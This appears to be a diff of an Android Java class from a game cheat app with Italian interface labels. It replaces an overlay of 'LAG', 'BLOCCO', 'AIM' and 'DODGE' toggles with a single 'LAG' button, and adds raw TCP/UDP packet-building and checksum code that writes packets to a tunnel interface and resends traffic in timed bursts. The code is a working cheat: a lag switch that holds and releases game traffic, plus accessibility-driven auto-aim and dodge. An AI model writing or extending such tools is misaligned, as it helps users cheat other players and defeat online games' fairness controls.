+            dp.setLength(len);
+            dp.setAddress(addr);
+            dp.setPort(port);
+            try {
+                s.send(dp);
             } catch (Exception e) {
-                sleep(80);
-            } finally {
-                if (ds != null) {
-                    try { ds.close(); } catch (Exception e) { }
-                }
+                try { s.close(); } catch (Exception e2) {}
+                s = null;
+            }
+
+            if (++burst >= (copy ? 10 : 16)) {
+                burst = 0;
+                sleep(copy ? 6 : 5);
             }
         }
+        try { if (s != null) s.close(); } catch (Exception e) {}
     }
 
-    private String best() {
-        String b = null;
-        int m = 1;
-        for (Map.Entry<String, Integer> e : hits.entrySet()) {
-            Integer v = e.getValue();
-            if (v == null) continue;
-            if (v > m) {
-                m = v;
-                b = e.getKey();
-            }
-        }
-        return b;
-    }
-
-    private GradientDrawable round(String color) {
-        GradientDrawable g = new GradientDrawable();
-        g.setColor(Color.parseColor(color));
-        g.setCornerRadius(16f);
-        return g;
-    }
-
-    private TextView btn(String label) {
-        TextView v = new TextView(this);
-        v.setText(label);
-        v.setTextColor(Color.WHITE);
-        v.setTextSize(13f);
-        v.setGravity(Gravity.CENTER);
-        v.setPadding(14, 8, 14, 8);
-        v.setBackground(round("#424242"));
-        return v;
-    }
-
-    private void calibra() {
-        if (cross != null) {
-            try { wm.removeView(cross); } catch (Exception e) { }
-            cross = null;
-        }
-        final SharedPreferences p = getSharedPreferences("cal", 0);
-        cross = new TextView(this);
-        cross.setText("+");
-        cross.setTextColor(Color.RED);
-        cross.setTextSize(30f);
-        cross.setGravity(Gravity.CENTER);
-        cross.setBackground(round("#66000000"));
-        crossLp = new WindowManager.LayoutParams(120, 120,
-                WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY,
-                WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE, PixelFormat.TRANSLUCENT);
-        crossLp.gravity = Gravity.TOP | Gravity.START;
-        int sx = (int) p.getFloat("ax", 0f);
-        int sy = (int) p.getFloat("ay", 0f);
-        if (sx <= 0) sx = 900;
-        if (sy <= 0) sy = 500;
-        crossLp.x = sx - 60;
-        crossLp.y = sy - 60;
-        cross.setOnTouchListener(new View.OnTouchListener() {
-            float dx;
-            float dy;
-            @Override public boolean onTouch(View v, MotionEvent e) {
-                int act = e.getActionMasked();
-                if (act == MotionEvent.ACTION_DOWN) {
-                    dx = crossLp.x - e.getRawX();
-                    dy = crossLp.y - e.getRawY();
-                    return true;
-                }
-                if (act == MotionEvent.ACTION_MOVE) {
-                    crossLp.x = (int) (e.getRawX() + dx);
-                    crossLp.y = (int) (e.getRawY() + dy);
-                    try { wm.updateViewLayout(cross, crossLp); } catch (Exception ex) { }
-                    return true;
-                }
-                if (act == MotionEvent.ACTION_UP) {
-                    p.edit().putFloat("ax", crossLp.x + 60f).putFloat("ay", crossLp.y + 60f).commit();
-                    try { wm.removeView(cross); } catch (Exception ex) { }
-                    cross = null;
-                    info("Attacco calibrato");
-                    return true;
-                }
-                return false;
-            }
-        });
-        wm.addView(cross, crossLp);
-        info("Trascina il + sul pulsante ATTACCO e rilascia");
-    }
-
-    private void show() {
-        if (!Settings.canDrawOverlays(this)) return;
-        wm = (WindowManager) getSystemService(WINDOW_SERVICE);
-        box = new LinearLayout(this);
-        box.setOrientation(LinearLayout.VERTICAL);
-        box.setGravity(Gravity.CENTER_HORIZONTAL);
-
-        panel = new LinearLayout(this);
-        panel.setOrientation(LinearLayout.VERTICAL);
-        panel.setBackground(round("#DD000000"));
-        panel.setPadding(10, 10, 10, 10);
-        panel.setVisibility(View.GONE);
-
-        lagBtn = btn("LAG: AUTO");
-        lagBtn.setOnClickListener(new View.OnClickListener() {
-            @Override public void onClick(View v) {
-                mode = (mode + 1) % 4;
-                ui();
-            }
-        });
-        panel.addView(lagBtn);
-
-        blocBtn = btn("BLOCCO: OFF");
-        blocBtn.setOnClickListener(new View.OnClickListener() {
-            @Override public void onClick(View v) {
-                toggleBlocco();
-            }
-        });
-        panel.addView(blocBtn);
-
-        aimBtn = btn("AIM: OFF");
-        aimBtn.setOnClickListener(new View.OnClickListener() {
-            @Override public void onClick(View v) {
-                if (AutoService.inst == null) { info("Attiva accessibilita"); return; }
-                AutoService.inst.aim = !AutoService.inst.aim;
-                ui();
-            }
-        });
-        panel.addView(aimBtn);
-
-        dodgeBtn = btn("DODGE: OFF");
-        dodgeBtn.setOnClickListener(new View.OnClickListener() {
-            @Override public void onClick(View v) {
-                if (AutoService.inst == null) { info("Attiva accessibilita"); return; }
-                AutoService.inst.dodge = !AutoService.inst.dodge;
-                ui();
-            }
-        });
-        panel.addView(dodgeBtn);
-
-        TextView calBtn = btn("CALIBRA ATTACCO");
-        calBtn.setOnClickListener(new View.OnClickListener() {
-            @Override public void onClick(View v) {
-                calibra();
-            }
-        });
-        panel.addView(calBtn);
-
-        LinearLayout.LayoutParams plp = new LinearLayout.LayoutParams(230, LinearLayout.LayoutParams.WRAP_CONTENT);
-        plp.bottomMargin = 10;
-        box.addView(panel, plp);
-
-        fab = new TextView(this);
-        fab.setTextColor(Color.WHITE);
-        fab.setTextSize(16f);
-        fab.setGravity(Gravity.CENTER);
-        fab.setBackground(round("#8E24AA"));
-        box.addView(fab, new LinearLayout.LayoutParams(150, 150));
-
-        info = new TextView(this);
-        info.setTextColor(Color.WHITE);
-        info.setTextSize(11f);
-        info.setGravity(Gravity.CENTER);
-        info.setBackground(round("#CC000000"));
-        info.setPadding(10, 4, 10, 4);
-        LinearLayout.LayoutParams ilp = new LinearLayout.LayoutParams(
-                LinearLayout.LayoutParams.WRAP_CONTENT, LinearLayout.LayoutParams.WRAP_CONTENT);
-        ilp.topMargin = 8;
-        box.addView(info, ilp);
-
-        lp = new WindowManager.LayoutParams(
-                WindowManager.LayoutParams.WRAP_CONTENT,
-                WindowManager.LayoutParams.WRAP_CONTENT,
-                WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY,
-                WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE, PixelFormat.TRANSLUCENT);
-        lp.gravity = Gravity.TOP | Gravity.START;
-        lp.x = 30;
-        lp.y = 250;
-
-        fab.setOnTouchListener(new View.OnTouchListener() {
-            float dx;
-            float dy;
-            int sx;
-            int sy;
-            boolean moved;
-
-            @Override public boolean onTouch(View v, MotionEvent e) {
-                int act = e.getActionMasked();
-                if (act == MotionEvent.ACTION_DOWN) {
-                    dx = lp.x - e.getRawX();
-                    dy = lp.y - e.getRawY();
-                    sx = (int) e.getRawX();
-                    sy = (int) e.getRawY();
-                    moved = false;
-                    return true;
-                }
-                if (act == MotionEvent.ACTION_MOVE) {
-                    if (Math.abs(e.getRawX() - sx) > 20 || Math.abs(e.getRawY() - sy) > 20) moved = true;
-                    if (moved) {
-                        lp.x = (int) (e.getRawX() + dx);
-                        lp.y = (int) (e.getRawY() + dy);
-                        try { wm.updateViewLayout(box, lp); } catch (Exception ex) { }
-                    }
-                    return true;
-                }
-                if (act == MotionEvent.ACTION_UP) {
-                    if (!moved) {
-                        if (panel.getVisibility() == View.VISIBLE) panel.setVisibility(View.GONE);
-                        else panel.setVisibility(View.VISIBLE);
-                    }
-                    return true;
-                }
-                return false;
-            }
-        });
-
-        wm.addView(box, lp);
-        ui();
-    }
+    // ---------------- UI ----------------
 
     private void ui() {
-        main.post(() -> {
-            try {
-                if (fab == null || info == null) return;
-                String label;
-                String color;
-                if (manual) {
-                    label = "BLOCCO";
-                    color = "#C62828";
-                } else if (!auto()) {
-                    label = NAMES[level()];
-                    color = "#616161";
-                } else if (running && hold) {
-                    label = "LAG";
-                    color = "#C62828";
-                } else if (running) {
-                    label = "APERTO";
-                    color = "#2E7D32";
-                } else {
-                    label = "AUTO";
-                    color = "#8E24AA";
+        wm = (WindowManager) getSystemService(WINDOW_SERVICE);
+        fab = new TextView(this);
+        int dp = (int) getResources().getDisplayMetrics().density;
+        fab.setText("LAG");
+        fab.setTextSize(15);
+        fab.setTextColor(Color.WHITE);
+        fab.setGravity(Gravity.CENTER);
+        fab.setTypeface(null, android.graphics.Typeface.BOLD);
+
+        lp = new WindowManager.LayoutParams(
+                72 * dp, 72 * dp,
+                WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY,
+                WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE,
+                PixelFormat.TRANSLUCENT);
+        lp.gravity = Gravity.TOP | Gravity.START;
+        lp.x = 24;
+        lp.y = 260;
+
+        fab.setOnTouchListener(new View.OnTouchListener() {
+            float dx, dy; int sx, sy; long t0; boolean moved;
+            @Override public boolean onTouch(View v, MotionEvent e) {
+                switch (e.getActionMasked()) {
+                    case MotionEvent.ACTION_DOWN:
+                        dx = lp.x - e.getRawX();
+                        dy = lp.y - e.getRawY();
+                        sx = lp.x; sy = lp.y;
+                        t0 = System.currentTimeMillis();
+                        moved = false;
+                        return true;
+                    case MotionEvent.ACTION_MOVE:
+                        lp.x = (int) (e.getRawX() + dx);
+                        lp.y = (int) (e.getRawY() + dy);
+                        if (Math.abs(lp.x - sx) > 18 || Math.abs(lp.y - sy) > 18) moved = true;
+                        wm.updateViewLayout(fab, lp);
+                        return true;
+                    case MotionEvent.ACTION_UP:
+                        if (!moved && System.currentTimeMillis() - t0 < 400) toggle();
+                        return true;
                 }
-                fab.setText(label);
-                fab.setBackground(round(color));
-                if (manual) {
-                    blocBtn.setText("BLOCCO: ON");
-                    blocBtn.setBackground(round("#C62828"));
-                } else {
-                    blocBtn.setText("BLOCCO: OFF");
-                    blocBtn.setBackground(round("#424242"));
-                }
-                if (mode == 0) {
-                    lagBtn.setText("LAG: AUTO");
-                    lagBtn.setBackground(round("#2E7D32"));
-                } else {
-                    lagBtn.setText("LAG: " + NAMES[level()]);
-                    lagBtn.setBackground(round("#1565C0"));
-                }
-                boolean a = AutoService.inst != null && AutoService.inst.aim;
-                boolean d = AutoService.inst != null && AutoService.inst.dodge;
-                if (a) {
-                    aimBtn.setText("AIM: ON");
-                    aimBtn.setBackground(round("#2E7D32"));
-                } else {
-                    aimBtn.setText("AIM: OFF");
-                    aimBtn.setBackground(round("#424242"));
-                }
-                if (d) {
-                    dodgeBtn.setText("DODGE: ON");
-                    dodgeBtn.setBackground(round("#2E7D32"));
-                } else {
-                    dodgeBtn.setText("DODGE: OFF");
-                    dodgeBtn.setBackground(round("#424242"));
-                }
-                String t = targetKey;
-                String tp = "attesa partita";
-                if (t != null) tp = t;
-                info.setText(NAMES[level()] + " · " + tp + "\nU" + uPkts + " R" + rPkts + " D" + dropped);
-            } catch (Throwable t) { }
+                return false;
+            }
         });
+        try { wm.addView(fab, lp); } catch (Exception e) {}
+        paint(0);
     }
 
-    private void info(String s) {
-        main.post(() -> {
-            try {
-                if (info != null) info.setText(s);
-            } catch (Throwable t) { }
-        });
+    private void paint(int st) {
+        state = st;
+        GradientDrawable g = new GradientDrawable();
+        g.setCornerRadius(20 * getResources().getDisplayMetrics().density);
+        g.setColor(st == 2 ? 0xDD00AA44 : (st == 1 ? 0xDDBB2222 : 0xDD141414));
+        g.setStroke(3, st == 2 ? 0xFF55FF99 : (st == 1 ? 0xFFFF6666 : 0xFF555555));
+        fab.setBackground(g);
+        fab.setText("LAG");
     }
 
-    private static int u16(byte[] b, int o) {
-        return ((b[o] & 0xFF) << 8) | (b[o + 1] & 0xFF);
+    // ---------------- UTILS ----------------
+
+    private void write(byte[] p) {
+        synchronized (wlock) {
+            try { tout.write(p); } catch (Exception e) {}
+        }
     }
 
-    private static long u32(byte[] b, int o) {
-        long v = (long) (b[o] & 0xFF) << 24;
-        v |= (long) (b[o + 1] & 0xFF) << 16;
-        v |= (long) (b[o + 2] & 0xFF) << 8;
-        v |= (long) (b[o + 3] & 0xFF);
-        return v;
+    private byte[] mk(int proto, byte[] sIp, int sp, byte[] dIp, int dp, int flags, int seq, int ack,
+                      int dlen, byte[] data, int off, int len) {
+        int seg = (proto == 17 ? 8 : 20) + len;
+        byte[] p = new byte[20 + seg];
+        p[0] = 0x45;
+        p[2] = (byte) (seg >> 8);
+        p[3] = (byte) seg;
+        p[4] = 0x30;
+        p[6] = 0x40;
+        p[8] = 64;
+        p[9] = (byte) proto;
+        System.arraycopy(sIp, 0, p, 12, 4);
+        System.arraycopy(dIp, 0, p, 16, 4);
+        int ic = csum(p, 0, 20);
+        p[10] = (byte) (ic >> 8);
+        p[11] = (byte) ic;
+
+        p[20] = (byte) (sp >> 8);
+        p[21] = (byte) sp;
+        p[22] = (byte) (dp >> 8);
+        p[23] = (byte) dp;
+
+        if (proto == 17) {
+            p[24] = (byte) (seg >> 8);
+            p[25] = (byte) seg;
+            if (len > 0) System.arraycopy(data, off, p, 28, len);
+            int uc = pseudo(sIp, dIp, 17, p, 20, seg);
+            if (uc == 0) uc = 0xFFFF;
+            p[26] = (byte) (uc >> 8);
+            p[27] = (byte) uc;
+        } else {
+            p[24] = (byte) (seq >> 24);
+            p[25] = (byte) (seq >> 16);
+            p[26] = (byte) (seq >> 8);
+            p[27] = (byte) seq;
+            p[28] = (byte) (ack >> 24);
+            p[29] = (byte) (ack >> 16);
+            p[30] = (byte) (ack >> 8);
+            p[31] = (byte) ack;
+            p[32] = 0x50;
+            p[33] = (byte) flags;
+            p[34] = 0x40;
+            if (len > 0) System.arraycopy(data, off, p, 40, len);
+            int tc = pseudo(sIp, dIp, 6, p, 20, seg);
+            p[36] = (byte) (tc >> 8);
+            p[37] = (byte) tc;
+        }
+        return p;
     }
 
-    private static void putU32(byte[] b, int o, long v) {
-        b[o] = (byte) (v >> 24);
-        b[o + 1] = (byte) (v >> 16);
-        b[o + 2] = (byte) (v >> 8);
-        b[o + 3] = (byte) v;
+    private static int csum(byte[] b, int off, int len) {
+        long sum = 0;
+        int i = off;
+        while (len > 1) {
+            sum += ((b[i] & 0xFF) << 8) | (b[i + 1] & 0xFF);
+            i += 2;
+            len -= 2;
+        }
+        if (len == 1) sum += (b[i] & 0xFF) << 8;
+        while ((sum >> 16) != 0) sum = (sum & 0xFFFF) + (sum >> 16);
+        return (int) (~sum & 0xFFFF);
     }
 
-    private static String ip4(byte[] b, int o) {
+    private static int pseudo(byte[] sIp, byte[] dIp, int proto, byte[] seg, int off, int len) {
+        long sum = 0;
+        sum += ((sIp[0] & 0xFF) << 8) | (sIp[1] & 0xFF);
+        sum += ((sIp[2] & 0xFF) << 8) | (sIp[3] & 0xFF);
+        sum += ((dIp[0] & 0xFF) << 8) | (dIp[1] & 0xFF);
+        sum += ((dIp[2] & 0xFF) << 8) | (dIp[3] & 0xFF);
+        sum += proto;
+        sum += len;
+        int i = off, n = len;
+        while (n > 1) {
+            sum += ((seg[i] & 0xFF) << 8) | (seg[i + 1] & 0xFF);
+            i += 2;
+            n -= 2;
+        }
+        if (n == 1) sum += (seg[i] & 0xFF) << 8;
+        while ((sum >> 16) != 0) sum = (sum & 0xFFFF) + (sum >> 16);
+        return (int) (~sum & 0xFFFF);
+    }
+
+    private static int be32(byte[] b, int o) {
+        return ((b[o] & 0xFF) << 24) | ((b[o + 1] & 0xFF) << 16) | ((b[o + 2] & 0xFF) << 8) | (b[o + 3] & 0xFF);
+    }
+
+    private static String ipStr(byte[] b, int o) {
         return (b[o] & 0xFF) + "." + (b[o + 1] & 0xFF) + "." + (b[o + 2] & 0xFF) + "." + (b[o + 3] & 0xFF);
     }
 
-    private static void putIp(byte[] b, int o, String s) {
+    private static byte[] ip2b(String s) {
         String[] p = s.split("\\.");
-        for (int i = 0; i < 4; i++) {
-            b[o + i] = (byte) Integer.parseInt(p[i]);
-        }
+        return new byte[]{(byte) Integer.parseInt(p[0]), (byte) Integer.parseInt(p[1]),
+                (byte) Integer.parseInt(p[2]), (byte) Integer.parseInt(p[3])};
     }
 
-    private static int csum(byte[] b, int len) {
-        long sum = 0;
-        for (int i = 0; i < len; i += 2) {
-            int hi = b[i] & 0xFF;
-            int lo = 0;
-            if (i + 1 < len) lo = b[i + 1] & 0xFF;
-            sum += (hi << 8) | lo;
+    private static boolean publicIp(String s) {
+        if (s.startsWith("10.") || s.startsWith("127.") || s.startsWith("192.168.")) return false;
+        if (s.startsWith("172.")) {
+            String[] p = s.split("\\.");
+            if (p.length > 1) {
+                int o = Integer.parseInt(p[1]);
+                if (o >= 16 && o <= 31) return false;
+            }
         }
-        while ((sum >> 16) != 0) sum = (sum & 0xFFFF) + (sum >> 16);
-        return (int) (~sum & 0xFFFF);
+        return !s.startsWith("169.254.");
     }
 
-    private static int csumPseudo(byte[] pkt, int off, int len, String sip, String dip, int proto) {
-        long sum = 0;
-        for (int i = 12; i < 20; i += 2) sum += u16(pkt, i);
-        sum += proto;
-        sum += len;
-        for (int i = off; i < off + len; i += 2) {
-            int hi = pkt[i] & 0xFF;
-            int lo = 0;
-            if (i + 1 < off + len) lo = pkt[i + 1] & 0xFF;
-            sum += (hi << 8) | lo;
-        }
-        while ((sum >> 16) != 0) sum = (sum & 0xFFFF) + (sum >> 16);
-        return (int) (~sum & 0xFFFF);
+    private static void sleep(long ms) {
+        try { Thread.sleep(ms); } catch (Exception e) {}
     }
 }
